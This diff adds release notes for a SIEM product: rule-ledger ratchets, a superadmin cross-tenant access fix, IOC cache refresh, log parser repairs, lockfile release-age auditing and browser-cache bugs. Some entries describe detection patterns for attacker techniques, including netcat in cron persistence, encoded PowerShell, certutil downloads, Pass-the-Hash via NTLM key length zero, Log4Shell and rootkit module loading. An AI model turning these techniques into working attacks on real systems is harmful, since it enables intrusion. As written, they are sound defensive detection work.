+### A counter cannot tell a deletion from a regression, so it now does the subtraction
+
+That distinction is the fix. A PROVEN count falls two ways — a rule stopped being
+demonstrated (a real regression, invisible otherwise) or a proven rule was
+deliberately deleted — and the ratchet called both the first, in a message
+insisting "that is a regression even though nothing looks broken". A ratchet that
+cries regression at a deliberate deletion gets regenerated to silence it, which
+is exactly how a real regression would slip through.
+
+It now checks whether the library shrank by as many rules as PROVEN and UNTESTED
+lost between them. Fully accounted → it says so and points at `--write`.
+Anything left over → it fails, and says the remainder is *a rule that is still
+shipping and no longer proved*.
+
+```
+note: PROVEN 472 → 461 is fully accounted for by 28 retired rule(s)
+      (11 proven + 17 untested). Regenerate the baseline: …--write
+```
+
+The baseline is regenerated from that measurement: **1,544 rules · 461 PROVEN ·
+1,081 UNTESTED (70.0%) · 0 DEAD · 0 NOISY · 2 POLICY**, and threshold rules
+counting benign traffic fell 11 → 10.
+
+### The gate that guards the baseline could never see it go stale
+
+`rules:verify` is database-backed and **skips entirely without `DATABASE_URL`** —
+every environment but one. CI's own comment records this class already: the gate
+once "lived in typecheck-and-tests, where no DATABASE_URL exists and it silently
+skipped on every run — 25 rules landed without scenarios and nothing said so."
+Moving the job fixed the skip; it did not give anyone a way to notice the
+*baseline* rotting, and CI has not executed a step on this repository in over a
+thousand runs.
+
+`rule-ledger-baseline-freshness` closes that from source alone. A rule must exist
+in the library to be seeded, so the library bounds any ledger run — and a
+baseline claiming MORE rules than the source defines is stale by construction.
+Restoring the shipped numbers makes it fail with the count:
+
+> the baseline claims 1572 rules but the library defines only 1562 — 10 rule(s)
+> were retired without regenerating it, so the ratchet is guarding a library that
+> no longer exists.
+
+`ALL_CLOUD_RULES` is exported so the library's size is countable without a
+database, which is the only thing that made a database-free check possible.
+
+### Gates
+
+- **`rule-ledger-baseline-freshness`, 7 assertions**, DB-free, in CI's
+  `security-gate`. Fails on the exact baseline that shipped.
+- `rules:verify` **7 / 7**, `rules:healthy` clean, `rules:reachable`
+  **1,544 / 1,544 reachable (100%)** — all three against a real PostgreSQL 16
+  with a pushed schema and a seeded tenant, which is the first time these have
+  been run rather than quoted here.
+- `security-regression` **3,093 / 3,093** · `parser-universe` **725 / 725** ·
+  `b57-extended-tenant-ioc` **28 / 28** · `tenant-workspace-predicate`
+  **17 / 17** · `b57-remediation` **48 / 48** · `control-plane-freshness`
+  **37 / 37** · `repo-integrity` **14 / 14** · `npm test`, `tsc`,
+  `npm run build` clean.
+
+### Left open, deliberately
+
+The audit's three quality items are coverage debt and review leads, not defects,
+and its own recommendation is to track rather than resolve them. **1,081 of 1,544
+rules (70.0%) have no scenario proof, 307 of them critical and 582 high** — the
+ledger reports that every run and the ratchet stops it growing silently, which is
+the mechanism that should pay it down. The 14 name-to-condition leads need
+analyst review before any logic changes. Scheduled and external response actions
+still need sandbox connectors.
+
+## [2.1081.0] - 2026-08-21
+
+Build 57's extended multi-tenant, AI and correlation audit: four findings, a
+fifth its worklog reproduced three times and its manifest does not list, and
+three defects found while gating the repairs.
+
+### A superadmin's reach followed their role, not their workspace
+
+With **Audit Tenant Alpha** showing in the top bar, the Log Sources page listed
+seven **Default Organization** sources and their **11,110,554 events**. The
+route's only tenant condition came from a helper that returns *undefined for any
+superadmin* — correct for the deliberate "All tenants" view, and applied
+regardless of what the operator had selected.
+
+It was reported as one route. It was one missing rule at ten places:
+
+- the source **list** (the reported one), and
+- **nine by-id routes behind it** — `GET`, `PATCH`, `DELETE`,
+  `rotate-token`, `test` and `poll-now` on a log source, plus
+  `integrations/:id/test`, `correlation-rules/:id` and `sla-configs/:id`. With
+  Alpha selected, a superadmin could read, edit, **delete**, or **rotate the
+  ingest token of** another tenant's source by pasting its id.
+
+The rule is not new. `assertTenantAccess()` has enforced it since B50-UI-003 —
+*"a superadmin's by-id reach follows their WORKSPACE, not their role alone… an
+object outside it is 404, exactly as it is for a normal user. Cross-tenant access
+remains available deliberately through the 'All tenants' aggregate view."* These
+routes filter in SQL instead of calling that helper, so they never inherited it.
+`workspacePredicate(column, req)` states the same rule where a query can use it,
+and the role-only helper is **deleted** rather than left available — an unused
+one is the next route's XTEN-001.
+
+**And the supplied patch would have broken the aggregate view.** It decided
+"is a tenant selected?" from `requestTenantId()`, which is documented to fall
+back to the caller's own tenant *precisely so single-tenant handlers never see
+the aggregate null*. Under `X-Selected-Tenant: all` it therefore returns the
+superadmin's own tenant, and `if (tenantId)` is never false — "All tenants"
+would have quietly become "my tenant". The middleware's own `viewAllTenants`
+flag is the only unambiguous signal, and it is what both the list and the
+predicate now read.
+
+The gate here had been asserting the defect. `tenant-predicate-fail-closed`
+contained `ok(tenantPredicate(col, true, "tenant-a") === undefined, "superadmin:
+no tenant predicate (unscoped by design)")` — the leak, pinned as intended
+behaviour, passing. A gate that pins the wrong invariant is worse than no gate:
+it makes the defect look deliberate. Rewritten as
+`tenant-workspace-predicate`, keeping the fail-closed assertions that were
+right and correcting the one that was not.
+
+### An indicator was live only when a timer said so — in one direction
+
+The realtime matcher rebuilds its in-memory index every five minutes, and the
+IOC write routes never refreshed it. An operator who added an indicator did not
+detect the next matching event; the audit measured it taking two events after
+expiry. Create now awaits the atomic refresh.
+
+The patch stopped there, and the two it left are the ones that **fail open**.
+A `PATCH` setting `isActive: false` is how an analyst retires a **false
+positive** — and `refreshIocCache()`'s own comment records that a deactivated
+indicator once *"kept firing alerts forever"*. Filtering the rebuild on
+`isActive` fixed the *forever*; it did not fix the five minutes. `DELETE` is the
+same: an alert naming an indicator that no longer exists is unactionable, the
+analyst follows the link and finds nothing. Both refresh now.
+
+### The event that proves ingestion works could not prove anything
+
+The contained source test always emitted `sourceIp: "127.0.0.1"`, so a
+source-specific indicator could never be tested and a loopback IOC would false-
+match every source. It uses the source's configured address now — **when that
+address is one address.** The column is documented "device IP/CIDR" and its
+create schema is `z.string().max(255)` with no format check, so it legitimately
+holds `10.0.0.0/8` and can hold free text; either would be written verbatim into
+an indexed `security_logs.source_ip` that IOC matching reads as an address — a
+value no indicator can match, in the one event whose entire purpose is to prove
+matching works.
+
+### An offense created by evidence kept none of it
+
+`fireIocAlert()` wrote neither the matching log id nor the indicator, so the
+stitcher produced an offense reading `log_count: 0, ioc_count: 0` for an
+incident that existed *solely* because of an IOC hit. Both are persisted now and
+merged across fingerprint deduplication.
+
+Two things in that merge are silent in review and were checked against a real
+**PostgreSQL 16** rather than reasoned about:
+
+- **It appended NULLs.** A log with no id inserts an *empty* array, not NULL — so
+  `EXCLUDED.source_log_ids IS NULL` is false while `EXCLUDED.source_log_ids[1]`
+  is NULL, and `NULL = ANY(...)` is NULL, which is **not a matched CASE arm**.
+  The merge fell through to `array_append(..., NULL)`. Measured: `{log-a}` became
+  `{log-a,NULL}`. The stitcher feeds this array straight into
+  `recordOffenseLogMappings`, so those NULLs become offense evidence rows
+  pointing at no log.
+- **It grew without limit.** A fingerprint-deduplicated alert is **one row**, and
+  an indicator on a busy address matches indefinitely, so `array_append` grows a
+  single row forever and grows the stitcher's mapping batch with it.
+  `duplicate_count` already carries the volume; the array is what an analyst
+  reads. Bounded at 100.
+
+Both proven by executing the real statement: seven hits, three distinct evidence
+ids at a cap of three, no NULLs, indicator evidence intact.
+
+### The banner counted one tenant behind, three times
+
+`EXT-003`, `EXT-007` and `EXT-009` in the worklog; in no manifest. Creating a
+tenant rendered its card while **Total Tenants** kept the old number — three
+cards above a banner reading 2 — until something else happened to refetch.
+
+Not a cache directive: `/api/tenants/health` is already `no-store` and the audit
+confirmed the server was right at every step. The banner is computed from
+`/api/tenants/health` and the mutation invalidated only `/api/tenants`. A page
+that renders a summary has to invalidate the query the **summary** comes from,
+not only the one its list does. Create and update now invalidate both.
+
+### And the repair broke a live security invariant
+
+Adding a three-line comment inside the stitched-offense literal pushed
+`createdBy: "system"` **492 characters** from `source: "alert_stitching"`, past
+the 400-character window security-regression invariant 248 enforces — the
+narrative engine early-returns on a null author, so that distance is the guard
+against a stitched offense silently ceasing to generate narratives. Caught by
+the suite, fixed by moving the prose above the literal and lifting the count into
+a named local rather than by widening a security assertion to accommodate a
+comment. Distance now 351.
+
+### Gates
+
+- **`b57-extended-tenant-ioc`, 28 assertions.** Reverting the repairs fails 19.
+- **`tenant-workspace-predicate`, 17 assertions**, replacing the file that
+  asserted the leak. It pins the superadmin-with-a-selection case directly, and
+  that a non-superadmin cannot reach the aggregate view by sending the flag.
+- Both run in CI's `security-gate`; neither needs a database.
+- `security-regression` **3,093 / 3,093** · `parser-universe` **725 / 725** ·
+  `b57-remediation` **48 / 48** · `control-plane-freshness` **37 / 37** ·
+  `repo-integrity` **14 / 14** · `npm-install-contract` **26 / 26** ·
+  `onboarding-progress-persistence` **24 / 24** · `overrides-parity` **52 / 52** ·
+  `ai-model-ssrf` **6 / 6** · `b47-ui-defects` **35 / 35** · `npm test`, `tsc`,
+  `npm run build`, `npm ci` clean.
+
+### Not verified here
+
+The audit's live workflow sequence — two provisioned tenants, a contained event
+through IOC matching into a stitched offense — needs the running stack it was
+performed against. The SQL was executed against a real PostgreSQL 16; everything
+else is asserted at the level it was changed, which is a smaller claim than the
+audit's.
+
+## [2.1080.0] - 2026-08-21
+
+### Fixed — parsers, so the rules above them can fire
+
+- **Sysmon Event 1 dropped the command line.** It was extracted at the top of the function and never put anywhere a rule could read it: the normalized text named the image and the parent and stopped. Conditions resolve `log.message`, so on the highest-volume, highest-value process-execution source there is, every detection written against what was actually RUN was dark — encoded PowerShell, rundll32/mshta/regsvr32 LOLBins, certutil downloads. The sibling 4688 parser had already been given this and this one had not.
+- **The Windows logon parser never read `KeyLength`.** A network logon that negotiated NTLM with a key length of ZERO is what a hash-relay tool produces and an ordinary NTLM session is not, so the shipped Pass-the-Hash rule — which keys on the package and the key length together — could match the raw JSON and nothing else.
+- **Cisco FMC dropped the signature name on its key-value form.** SFIMS syslog quotes it and the FMC KV form does not, and only the quoted spelling was read. So the Snort rule name — the entire content of an intrusion event, and the only text saying WHAT was detected — was discarded, and the record fell to a fallback rendering a bare `Blocked src -> dst policy=`, empty assignment included.
+
+### Fixed — rules
+
+- **Pass-the-Hash**, **AWS IAM User Created**, **Kubernetes Secret Accessed** and the **malicious-user-agent** rule were each keyed only on RAW vendor keys their parser rewrites. Each now carries the parsed spelling alongside: `auth=NTLM keyLength=0` in either order, `CreateUser by arn:aws:iam::…`, `get|list|watch secrets`, and `ua=` — which is what the WAF, web-access and proxy parsers all write.
+- **Log4Shell** gained a branch for a product that has already NAMED the attempt rather than carrying its payload. A PAN-OS or FMC record normalises to the signature name; every payload branch missed the one source that had already done the detecting.
+- **`nc ` was not netcat.** The precision lint's one real flag: the Linux cron persistence rule matched the tail of any word ending in "nc" before a space — maintenance, instance, sync, since, balance, performance, all routine in cron output. Paired with a first condition any line mentioning crontab satisfies, that made a HIGH-severity persistence alert fire on ordinary scheduled jobs.
+
+### Measured, not asserted
+
+- rule-vocabulary audit: RAW-ONLY **112 → 108**, matches-after-parsing **524 → 536**.
+- rule-precision lint: **3 flags → 2**, and both survivors are genuine malware-family names (`rO0AB`, `FinSpy`).
+- false-positive bench, run against a live database with all **1,511** enabled rules loaded over **40,800** benign events: **0.00%**, "noise did not increase".
+- The user-agent widening was first written with a lazy `.{0,80}?` and the shipped ReDoS shape guard **rejected** it — which would have left the rule unable to fire at all, the very state being fixed. Reshaped to mirror the original's single `.*`.
+
+### Gates
+
+- parser-universe block **3cd**, thirteen assertions. Each fix fails on revert and none crashes, and the block runs the REAL rule text against the REAL parsed message rather than asserting on source text. It pins both negatives too: a negotiated key length is not a pass-the-hash, and "maintenance " is not netcat.
+- Ledger: **177 fixed, 2 open**.
+
+## [2.1079.0] - 2026-08-20
+
+### The audit's third tier — and two three-way clusters
+`npm run rules:names` at 0.66–0.99. Ten more rules retired, including two clusters of three:
+
+- **COM object hijacking under three names** — `COM Object Hijacking`, `COM Object Hijacking for Persistence`, `Windows COM Object Hijacking`.
+- **Four kernel-module rules that were really two detections** — a module *loading*, and a module *being a rootkit*. `Linux Kernel Module Loaded` + `Kernel Module Loaded` collapsed into one; `Linux Kernel Module Rootkit` + `Linux Kernel Module Rootkit Insertion` into the other, with the rootkit branches removed from the loading rule so one malicious `insmod` raises one alert.
+
+Also retired: `Return-Oriented Programming Chain Detected`, `Heap Spray Attack Pattern`, `Fast-Flux DNS Infrastructure Detected`, `Windows DCOM Lateral Movement`, `WMI Subscription for Persistence`, and `Kubernetes Secret Bulk Enumeration`.
+
+That last one is the plainest case the audit has turned up. Its first condition was:
+
+```
+{ field: "message", operator: "contains", value: "kubernetes" }
+```
+
+Which is every line a cluster emits.
+
+### Six survivors rewritten, not unioned
+- **A ROP chain is not something a log narrates — it is something a mitigation reports.** The rule now reads Exploit Guard's own mitigation names (`StackPivot`, `SimExecFlow`, `Caller`) alongside the `ret2libc`/`ret2plt` family and an explicit DEP/NX/CFG bypass. An Exploit Guard policy being *applied* stays quiet.
+- **A task registered through the COM interface leaves no `schtasks.exe` command line** — which is the entire reason `Scheduled Task Created via API` exists. It now reads `RegisterTaskDefinition`, `Schedule.Service`, and a 4698 whose task definition carries `<Hidden>true</Hidden>`. An ordinary `schtasks /create` belongs to the other scheduled-task rule and stays there.
+- Heap spray reads the artefacts — `0x0c0c0c0c`, `0x0a0a0a0a`, a NOP sled, Exploit Guard's `HeapSpray` mitigation — rather than the phrase.
+
+### Two defects caught by the process rather than shipped
+**A first draft of the COM rule accused every MSI installer.** It carried a hive-agnostic CLSID branch: `CLSID {…} InprocServer32 … set`. But COM hijacking is *defined* by the write landing in the **user** hive and shadowing the machine one. An `HKLM\SOFTWARE\Classes\CLSID\…\InprocServer32` write is how COM registration normally works, and the prover's benign case caught it before it reached the corpus.
+
+**The kernel-module merge took a scenario dark** until the kernel's own wording was read directly:
+
+```
+module verification failed: signature and/or required key missing - tainting kernel (rootkit.ko)
+```
+
+`module verification failed` and `tainting kernel` are exactly what the retired rules were reaching for with `modprobe.*unsigned.*module` — and unlike that phrasing, the kernel actually prints them. Its cost is stated in the rule rather than hidden: a DKMS-built vendor module (nvidia, VirtualBox) on a host without the vendor's signing key prints the same line. That is a real alert in a hardened estate and noise in a workstation fleet, and it should be tuned per tenant rather than by weakening the rule, because the kernel says nothing else about it.
+
+### Honest limits
+- **1,098 of 1,572 rules (70%) are still UNTESTED** — 310 critical, 589 high.
+- 36% of rule branches still need a verdict word. Reported every run, not gated.
+- **125 name-collision pairs remain, 61 sharing a technique** — from 167 / 103 when the audit was written three releases ago. Each tier is harder than the last: the remaining pairs differ by two or more real words, so more of them will turn out to be genuinely distinct rules.
+
+### Gates
+- Detection efficacy **612/612**.
+- False-positive rate **0.00%** across 426 benign templates.
+- Alert multiplicity **1.43**, worst 4.
+- Security-regression 3,093 invariants. Reachability **100%**. Rule ledger DEAD 0, NOISY 0.
+- Dead-branch, substring-collision, parser claim-gate, healthy-state, repo-integrity: all clean.
+- UNTESTED 1,104 → **1,098**; shipped rules 1,582 → **1,572**.
+
+## [2.1078.0] - 2026-08-21
+
+The rest of Build 57's remediation package, and three defects found while
+gating it. 2.1077.0 covered `PKG-001`, `ONB-023/024/025` and `CORE-003`; this is
+`ING-006`, `ING-007`, `AI-008` and `LOCK-001`'s missing half.
+
+### The fix for the install blocker shipped seven packages a day old
+
+2.1077.0 regenerated `package-lock.json`, which the manifest asked for and the
+blocker required. It was regenerated with a plain `npm install
+--package-lock-only` — and **npm has no `minimumReleaseAge`**. pnpm has one and
+this repo declares seven days, so the npm lock resolved onto whatever the
+registry had published that morning: seven entries inside the window,
+`@smithy/core`, `@smithy/node-http-handler` and `@smithy/signature-v4` at
+**~27 hours old**.
+
+That is B54-INST-001 reintroduced by the fix for the npm blocker, and it was
+invisible for the reason it was invisible the first time: `npm run audit:age`
+reads `pnpm-lock.yaml`. It reported clean, correctly, about the other file —
+while `install.sh` installs from the one nobody was checking.
+
+`tools/supply-chain-age-audit.mjs` already named this case in its own header,
+"a lockfile produced by a different package manager", and the code below that
+paragraph did not implement it. It reads both now. The npm lock's `packages`
+keys are install *paths*, so one version legitimately appears at many of them
+and the pnpm parser's shortfall check would fire on every healthy file; the npm
+reader throws on the failure this format can actually have — an entry yielding
+no name or no version. Audited surface: 1,053 → **1,280** entries.
+
+npm cannot express "at least N days old", but it can express "as the registry
+stood at T". `npm run lock:npm` reads `minimumReleaseAge` from
+`pnpm-workspace.yaml` and hands `now - window` to npm as `--before`, so the npm
+side obeys a policy npm has no setting for, from the same declared number. All
+1,280 entries predate the window now.
+
+### Nothing ran `npm ci` against the thing a customer downloads
+
+Every CI job installs in a **checkout**. A customer downloads the release
+archive — `git archive` of the tag — and runs `install.sh`, which runs `npm ci`.
+Four releases shipped a package that could not complete that command, and it took
+an outside auditor to find out.
+
+`release-artifact-installs` builds the exact archive GitHub publishes, extracts
+it to a clean directory with **no warm npm cache**, runs the command `install.sh`
+runs with the flags it uses, and asserts `install.sh`'s own success test — that
+`node_modules/.bin/vite` exists. It greps `install.sh` for both, so the gate
+cannot drift from the script it stands in for. It does not run `install.sh`:
+that needs root, a supported distro and PostgreSQL. It runs its dependency
+stage, and says so.
+
+### A source test wrote a real event and left the card saying nothing happened
+
+The contained test enqueues a synthetic entry through the generic writer, which
+aggregates by source *type* and has no source id to attribute back. So the test
+genuinely wrote a row, reported success, and left the source reading
+**`configuring`, 0 events, no last-event time** — the operator's only evidence
+that ingestion works said it did not. `lastEventAt`, `eventsReceived`,
+`errorMessage` and `status` are updated on the exact row now, through the same
+tenant-checked predicate that loaded it, and an explicit `paused` is preserved:
+an operator may test the writer while deliberately keeping the listener down.
+
+The page then refetched the inventory — into `Cache-Control: private,
+max-age=30, stale-while-revalidate=120`. **A React Query invalidation cannot
+evict an HTTP response from the browser's cache**, so the refresh was answered
+from the pre-test snapshot for the next thirty seconds. `no-store` now: status
+and counters are operational state.
+
+### The gate for that class could not see either half of it
+
+2.1075.0 built a cross-reference — every `/api` key the client invalidates after
+a mutation, against every GET that sets a browser-cacheable directive — and it
+reported clean through all of this. Two blind spots, and the log-source endpoint
+fell into both:
+
+- **Query keys.** The matcher required a double quote. The client writes 122 keys
+  and it read **103**, silently ignoring nineteen single-quoted ones —
+  `/api/siem/log-sources` among them.
+- **Route declarations.** It matched `app.get(...)` only. Routes on an Express
+  Router carry a path *relative* to wherever `routes.ts` mounts them, so
+  `/api/siem/log-sources` is written `router.get("/log-sources", …)`. It saw
+  **none** of the 97 router-declared GET routes.
+
+Both fixed — mount prefixes resolved from `routes.ts` rather than hardcoded, so a
+router whose prefix cannot be resolved fails instead of passing quietly — and the
+widened gate immediately found a **third instance nobody had reported**:
+`GET /api/siem/correlation-rules` is `private, max-age=60,
+stale-while-revalidate=300` and is invalidated by create, edit, delete *and*
+enable/disable. Deleting a correlation rule left it on the page under the toast
+announcing its deletion, for a minute, exactly as the AI-model card did. Now
+`no-store`, with its server-side `CacheService` entry untouched, so dropping the
+browser directive costs no query.
+
+`GET /api/offenses/:id/narrative` is `no-store` too. 2.1077.0 made that card poll
+every five seconds; the poll is worth only as much as the response not being
+cached, and the route set no directive at all — uncacheable today only because
+nothing gives a heuristic a lifetime to compute.
+
+### A local Ollama model could never pass its own connection test
+
+The model form saves Local / Self-Hosted as `modelType: "local"`, so nothing in
+the record said "ollama". Provider detection was by hostname, `"local"` matched
+none of the cloud branches, and the OpenAI-compatible fallback appended its
+standard path to an endpoint that already had one:
+
+```
+POST http://127.0.0.1:11434/api/chat/v1/chat/completions
+```
+
+A perfectly healthy local runtime failed its own test, and the endpoint it
+reported was not the one the operator had configured. `testAiModel` now
+classifies Ollama by declared type, by port 11434, **and by the `/api/chat` path
+the UI actually persists** — the condition that covers a custom port — and sends
+Ollama's native chat payload to the endpoint as given. The branch rewrites only
+the path and never the host, so the SSRF pre-flight still checks the target that
+is requested.
+
+### One Go file, and the gate that never looked at it
+
+`agent-addons/ebpf-linux/abi_test.go` was not gofmt-clean. It stayed that way
+because `ci.yml`'s gofmt gate runs with `working-directory: go-processor`, so
+`gofmt -l .` had never seen the add-on modules. Formatted, comment columns
+realigned for the tab-indented form gofmt produces, and `agent-addons.yml` runs
+the same gate over `agent-addons/` so both sidecar modules are covered.
+
+### Gates
+
+- **`b57-remediation`, 48 assertions.** Reverting the remediation set fails 33 of
+  them, each fix named by the assertion that goes red.
+- **`control-plane-freshness-and-recovery` 34 → 37.** With the log-source fix
+  reverted it names `/api/siem/log-sources at server/routes/productionSiem.ts:289
+  — invalidated by /api/siem/log-sources`, the finding it could not see before.
+- **`dependency-overrides-parity` 32 → 52**, including the npm override rule as
+  arborist implements it, and the requirement that the five release-age pins
+  stay exact versions under whichever legal form is used.
+- `npm-install-contract` **26 / 26** · `onboarding-progress-persistence`
+  **24 / 24** · `security-regression` **3,093 / 3,093** · `repo-integrity`
+  **14 / 14** · `b47-ui-defects` **35 / 35** · `ai-model-ssrf` **6 / 6** ·
+  age audit **1,280 / 1,280** · `npm ci` from the extracted archive **948
+  packages, exit 0** · `tsc`, `npm run build`, `npm test` clean.
+
+### Not verified here
+
+The manifest's runtime acceptance tests — onboarding through Step 8 in a browser,
+a contained source test against a live writer, the narrative timeout against a
+real unreachable provider, a `docker build` — need a PostgreSQL-backed running
+stack this sandbox does not have. Each fix is asserted at the level it was made,
+which is a smaller claim than the manifest's.
+
+Separately: CI has not executed a step on this repository for well over a
+thousand runs. Every job across every workflow fails within two seconds and
+downloads no log, which is a runner/account condition rather than a repository
+defect. The two new jobs were run locally, command for command.
+
+## [2.1077.0] - 2026-08-21
+
+This release comes from an external first-time-installation audit that did
+something the previous five did not: it shipped a **patched source archive**
+rather than a list of findings. Every repair in it was reproduced against
+current main before being taken, and re-authored here with the tests the patch
+did not include.
+
+### The first command in every document failed
+
+```
+$ npm install
+npm error code EOVERRIDE
+npm error Override for @aws-sdk/client-s3@^3.1106.0 conflicts with direct dependency
+```
+
+The supply-chain release-age fix pinned five packages in package.json's
+`overrides` **and** in `pnpm-workspace.yaml`, and left `dependencies` on the
+caret ranges they already had:
+
+| Package | dependency | override |
+|---|---|---|
+| `@aws-sdk/client-s3` | `^3.1106.0` | `3.1110.0` |
+| `uuid` | `^13.0.0` | `13.0.2` |
+| `openid-client` | `^6.6.4` | `6.8.5` |
+| `input-otp` | `^1.4.2` | `1.4.2` |
+| `@types/pg` | `^8.11.10` | `8.21.0` |
+
+npm refuses an override that names a **direct** dependency unless the two specs
+are identical — including the last row, where a caret range and an exact pin
+resolve to the same version and still conflict. `npm ci` failed as well, with
+npm's own message claiming the lockfile is missing or predates lockfileVersion 1;
+the lockfile is present and is version 3.
+
+That is the path `README.md`, `GETTING_STARTED.md` and `DEPLOYMENT.md` document,
+the one both Dockerfile stages run, and the one every CI job begins with. pnpm
+was verified when the pins landed. npm was not.
+
+The five dependencies now carry the exact versions their overrides already
+demanded — the same values as the pnpm release-age pins, so both managers agree
+about what is installed — and `package-lock.json` is regenerated to match. On a
+clean extract `npm ci` installs 948 packages and exits 0; the pnpm path is
+unchanged, with `pnpm install --frozen-lockfile`, `pnpm check` and `pnpm build`
+all still exiting 0 and `pnpm-lock.yaml` untouched.
+
+`tests/npm-install-contract.test.ts` is the gate that was missing. Note what it
+is **not**: `dependency-overrides-parity` already compares the npm and pnpm
+override blocks against each other, and they agreed perfectly — the two managers
+were consistently configured, and one of them could not install the project.
+Nothing asked that question. Now something does, and it fails on the exact
+defect that shipped.
+
+### A wizard that recorded nothing and said it had
+
+`POST /api/onboarding/complete-step` did this:
+
+```ts
+const progress = {
+  id: `onb_${userId}`,
+  currentStep: stepNumber + 1,
+  completedSteps: [stepNumber],
+  startedAt: new Date().toISOString(),
+  …
+};
+res.json(progress);
+```
+
+Every field invented, `completedSteps` claiming exactly one step regardless of
+what came before, and nothing written to `onboarding_progress`. Each step
+answered 200 with a convincing shape, so the wizard advanced. The sibling GET
+reads the real row — so on reload, an operator who had completed seven steps was
+shown that they had completed none, and the eight steps of setup they had typed
+in were gone.
+
+`storage.completeOnboardingStep` had been implemented against the real table the
+whole time, and had **zero callers**. A fabricated response and a working
+implementation, side by side, and no test in the suite that asked which one the
+route used.
+
+Two more defects in the same flow, both reachable only once persistence worked:
+
+- Completing the final step advanced `currentStep` to `totalSteps + 1`, so a
+  finished record rendered **"Step 9 of 8"** over an empty wizard body.
+- **Launch ExSIEM** was `onClick={() => window.location.href = "/"}` — it
+  navigated without completing step 8, so onboarding sat at 7 of 8 permanently
+  on an account that had finished it. It now runs the same completion handler as
+  Next and navigates from the mutation's success path, so a failed save keeps the
+  operator on the wizard instead of stranding the record.
+
+`tests/onboarding-progress-persistence.test.ts` exercises the real completion
+logic against an in-memory row — accumulation, the cap, re-completion,
+per-record `totalSteps` — and pins the route and the button. There was no
+onboarding test of any kind before this, which is how an endpoint that persisted
+nothing survived.
+
+One thing deliberately left undone: the wizard's answers are now stored, but
+still not applied to tenant settings. Nothing reads them today. Wiring that up
+is a separate change with its own schema questions, and inventing it here would
+have been a different feature wearing a bug fix's clothes.
+
+### Generate, and nothing happens
+
+The narrative endpoint only queues background work. The card refetched **once**,
+three seconds later, then fell back to "No narrative yet" — a state
+indistinguishable from never having asked. On an install with no reachable AI
+model, which is every fresh install, an analyst could press Generate repeatedly
+and be told nothing at all.
+
+It now polls while generation is expected to be running, stops the moment the
+narrative arrives, and after a minute says what is actually wrong: generation
+runs against the model assigned to this tenant, the usual cause is that none is
+enabled or its endpoint cannot be reached, here is the link to AI Model
+Management, retry when it is fixed.
+
+### Two things this release does not claim
+
+The audit's Docker finding — "the archive lacks `package-lock.json`, so
+`npm ci` exits EUSAGE" — describes the zip they were given; the lockfile is
+committed here. The Dockerfile *was* broken, for the EOVERRIDE reason above, and
+is fixed by the same change. Docker itself could not be exercised in this
+environment, so that is stated rather than claimed.
+
+And the CI gates referenced throughout this changelog have not been running.
+Every workflow run on `main` has failed within two to three seconds with no
+runner assigned (`runner_id: 0`, no steps executed) — an account-level Actions
+condition, not repository content. The gates exist and pass locally, which is
+where every result in these notes comes from.
+
+## [2.1076.0] - 2026-08-21
+
+### Fixed
+
+- **Check Point's pipe swallowed the whole line.** Log Exporter, the shape every current deployment ships, separates fields with a PIPE and no spaces, and the bare-value class was `\S+`. The first `key=` therefore took the entire remainder: `action` came back as a hundred-character string no verdict vocabulary matches, and `src`, `dst`, `rule_name` and everything after them were never keys at all — a drop of inbound RDP with no source, no destination and no rule. Log Exporter values also legitimately contain spaces (the firewall blade's own product name is "VPN-1 & FireWall-1"), so pipe-delimited lines are split on the pipe and keep each value whole; the whitespace-delimited OPSEC form keeps its original scan.
+- **The firewall blade was filed as a VPN.** Only reachable once `product` began parsing at all: a substring test for "vpn" matched Check Point's own name for the FIREWALL blade, so every ordinary drop landed in the VPN category.
+- **SentinelOne said only the threat's name.** A threat still sitting at `not_mitigated` and one that was quarantined produced the identical message. `not_mitigated` also fell out of the verdict vocabulary — the same trap the Sophos cleanup path hit, where the one status meaning THE MALWARE IS STILL RUNNING sat outside the words a rule can filter on while the harmless successful containment sat inside them. And `agentRealtimeInfo` was read for the hostname three lines above but not for the address, so an ordinary /threats record named the endpoint with no address to join it to.
+- **FortiGate's generic sentence hid the specifics.** FortiGate almost always sends a `msg=`, and on a UTM record it reads "URL belongs to a denied category in policy" while the domain, the category, the URL and the threat name sit in their own keys. The composed fallback that named them was only reached when `msg=` was ABSENT. On every UTM subtype `hostname=` is the DESTINATION domain, so it no longer falls into the column naming the device that did the blocking.
+- **pfSense showed the raw CSV.** Thirty comma-separated tokens in which the parser had already located the interface, the direction, the tracker and both endpoints, and then displayed none of them. The tracker is the id an administrator types into the rule list to find which rule fired.
+- **Wazuh had no parser.** One of the most widely deployed open-source HIDS stacks reached the generic JSON fallback: a level-10 alert — "multiple authentication failures followed by a success", a brute force that SUCCEEDED — arrived at `info` with no action, no user and no rule id. `rule.level` is Wazuh's own 0-15 scale and the whole point of the product's triage.
+
+### Gates
+
+- parser-universe block **3cc**, seventeen assertions through `parseLogLine`. Each fix fails on revert and none crashes. The block pins what the changes must not cost: a quarantined SentinelOne threat is still not reported as allowed, Wazuh's banding still separates a level-13 from a level-3, and a level outside its own 0-15 scale is still not a Wazuh alert.
+- Ledger: **172 fixed, 2 open**.
+
+## [2.1075.0] - 2026-08-21
+
+### The refetch was answered from the browser's own cache
+
+Two findings, one cause. Deleting an AI model showed the toast "Model deleted —
+The model configuration has been removed" and left the card on the page.
+Enrolling the first endpoint rendered the agent's card with the summary above it
+still reading `0 Agents`, `0 Online`, `0 Offline`.
+
+Neither is a server bug. The auditor checked: the `ai_models` row was gone from
+PostgreSQL, `GET /api/agents/summary` with `cache: 'no-store'` returned
+`total: 1`, and the client's React Query invalidation was firing correctly in
+both cases. The responses were simply marked cacheable —
+`private, max-age=300, stale-while-revalidate=900` on `/api/ai-models`,
+`private, max-age=10` on `/api/agents/summary` — and **query invalidation cannot
+evict an HTTP response from the browser's cache**. The refetch is served from
+it. Invalidating a client-side cache in front of a browser cache holding the
+same URL is a no-op for exactly as long as the `max-age` says.
+
+Fixing the two reported endpoints would have left the class open, so the class
+is what was checked: every `/api` query key the client invalidates after a
+mutation, cross-referenced against every GET route that sets a browser-cacheable
+directive. That found **eight**, not two:
+
+| Endpoint | Was | Invalidated by |
+|---|---|---|
+| `/api/ai-models` | `max-age=300, stale-while-revalidate=900` | model create/update/delete |
+| `/api/agents/summary` | `max-age=10` | agent enrollment, revocation, group assignment |
+| `/api/tenants` | `max-age=120, stale-while-revalidate=600` | tenant create/update |
+| `/api/tenants/health` | `max-age=30` | tenant mutations |
+| `/api/dashboard-stats` | `max-age=30` | offense and demo-data mutations |
+| `/api/iocs/count` | `max-age=15` | IOC create/import |
